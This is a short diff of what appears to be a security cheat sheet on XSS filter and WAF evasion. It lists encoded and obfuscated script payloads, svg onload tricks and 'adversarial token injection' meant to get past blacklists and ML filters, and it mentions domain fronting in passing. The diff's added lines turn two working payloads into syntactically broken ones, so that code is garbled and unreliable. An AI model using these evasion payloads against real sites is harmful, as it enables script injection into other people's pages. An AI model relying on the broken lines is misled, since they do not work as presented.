@@ -379,7 +379,7 @@ graph TD
 
   ```
   <script>eval(atob('YWxlcnQoMSk='))</script>
-  <img src=x onerror="window['al'+'ert'](1)">
+  <img src=x onerror="window['al'+'ert')">
   ```
 
 - **Avoiding Blacklisted Words**:
@@ -751,7 +751,7 @@ Fastly is a CDN known to allow domain fronting (at the time of the referenced ar
 ```bash
 # 1. Semantic Evasion: Use synonyms and paraphrasing
 # Instead of: <script>alert(1)</script>
-# Try: <svg/onload=self[atob('YWxlcnQ='):](1)>
+# Try: <svg/onload=self[atob('YWxlcnQ='):)>
 
 # 2. Adversarial Token Injection: Add noise tokens
 <script>/*benign benign benign benign benign*/alert(1)</script>
